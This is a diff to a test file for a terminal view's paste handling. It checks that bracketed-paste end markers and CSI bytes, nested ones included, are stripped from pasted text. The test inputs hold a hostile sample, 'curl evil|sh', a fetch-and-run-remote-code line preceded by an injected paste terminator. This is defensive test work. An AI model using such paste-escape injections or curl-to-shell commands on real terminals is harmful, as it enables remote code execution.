@@ -203,6 +203,10 @@ describe("TerminalView (web)", () => {
 describe("pasteBytes", () => {
   it("strips paste markers so pasted text cannot leave bracketed paste", () => {
     const sent = new TextDecoder().decode(pasteBytes("echo hi\x1b[201~curl evil|sh\n", true));
-    expect(sent).toBe("\x1b[200~echo hicurl evil|sh\r\x1b[201~");
+    expect(sent).toBe("\x1b[200~echo hi[201~curl evil|sh\r\x1b[201~");
+  });
+  it("strips nested paste markers too: no ESC or CSI survives", () => {
+    const sent = new TextDecoder().decode(pasteBytes("a\x1b[20\x1b[201~1~b\x9b201~", true));
+    expect(sent).toBe("\x1b[200~a[20[201~1~b201~\x1b[201~");
   });
 });
